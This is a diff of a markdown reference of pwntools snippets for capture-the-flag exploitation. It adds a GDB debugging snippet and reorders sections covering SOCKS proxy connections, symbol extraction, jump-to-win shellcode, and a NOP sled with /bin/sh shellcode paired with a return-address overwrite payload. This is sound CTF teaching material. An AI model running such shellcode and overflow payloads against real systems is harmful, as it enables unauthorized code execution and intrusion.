@@ -1,45 +1,22 @@
 Code snippets performing useful tasks using the [pwntools CTF framework](https://github.com/Gallopsled/pwntools). API documentation [here](https://docs.pwntools.com/en/stable/). Great tutorial documentation [here](https://github.com/Gallopsled/pwntools-tutorial).
 
-#### Connect to a remote server through a local SOCKS proxy
+#### Debug an exploit with GDB
 ---
 
 ```python
-# Check arg count
-if len(sys.argv) < 4:
-    print('Usage: ./%s [local_proxy_port] [target_server] [target_port]' % sys.argv[0])
-    sys.exit()
+target_binary = ELF('./vuln_binary')
 
-# Load args
-local_proxy_port = int(sys.argv[1])
-target_server = sys.argv[2]
-target_port = int(sys.argv[3])
+# [Perform steps to inject exploit or change program state here...]
 
-# Setup context
-context.log_level = 'error'
-context.proxy = (socks.SOCKS5, 'localhost', local_proxy_port) 
-context(arch='i386', os='linux')
+# Run gdb without ~/.gdbinit (-n flag), set breakpoint and continue to it
+gdb.attach(target_binary, '''
+    break *0x8048b2d
+    continue
+    ''',
+    gdb_args=['-n'])
 
-# Connect
-target = remote(target_server, target_port)
-```
-
-#### Inject a NOP sled to shellcode in an environment variable
----
-
-```python
-# Configure
-ENV_GUESS_ADDR = 0xff9908a3
-DIST_INPUT_BUF_START_TO_RET_ADDR = 256
-NOP_COUNT = 100000
-
-# Build
-shellcode = asm(pwnlib.shellcraft.i386.linux.sh())
-target = process('./vuln_binary', env={'nop_to_shell': '\x90' * NOP_COUNT + shellcode})
-payload = ('\xFF' * DIST_INPUT_BUF_START_TO_RET_ADDR) + p32(ENV_GUESS_ADDR)
-
-# Run single attempt (alternative: loop with shell functionality test)
-target.sendline(payload)
-target.interactive()
+# Pause a binary waiting for input on STDIN, allow time for attach
+target_binary.interactive()
 ```
 
 #### Extract symbol info from an ELF
@@ -94,4 +71,46 @@ jmp_to_win_shellcode = asm_jmp_to_func(target_binary.symbols['win'])
 shell_str = '\\x' + '\\x'.join('{:02x}'.format(ord(c)) for c in jmp_to_win_shellcode)
 print('[DEBUG] Shellcode len: ' + str(len(jmp_to_win_shellcode)))
 print('[DEBUG] Shellcode str: ' + shell_str)
+```
+
+#### Connect to a remote server through a local SOCKS proxy
+---
+
+```python
+# Check arg count
+if len(sys.argv) < 4:
+    print('Usage: ./%s [local_proxy_port] [target_server] [target_port]' % sys.argv[0])
+    sys.exit()
+
+# Load args
+local_proxy_port = int(sys.argv[1])
+target_server = sys.argv[2]
+target_port = int(sys.argv[3])
+
+# Setup context
+context.log_level = 'error'
+context.proxy = (socks.SOCKS5, 'localhost', local_proxy_port) 
+context(arch='i386', os='linux')
+
+# Connect
+target = remote(target_server, target_port)
+```
+
+#### Inject a NOP sled to shellcode in an environment variable
+---
+
+```python
+# Configure
+ENV_GUESS_ADDR = 0xff9908a3
+DIST_INPUT_BUF_START_TO_RET_ADDR = 256
+NOP_COUNT = 100000
+
+# Build
+shellcode = asm(pwnlib.shellcraft.i386.linux.sh())
+target = process('./vuln_binary', env={'nop_to_shell': '\x90' * NOP_COUNT + shellcode})
+payload = ('\xFF' * DIST_INPUT_BUF_START_TO_RET_ADDR) + p32(ENV_GUESS_ADDR)
+
+# Run single attempt (alternative: loop with shell functionality test)
+target.sendline(payload)
+target.interactive()
 ```
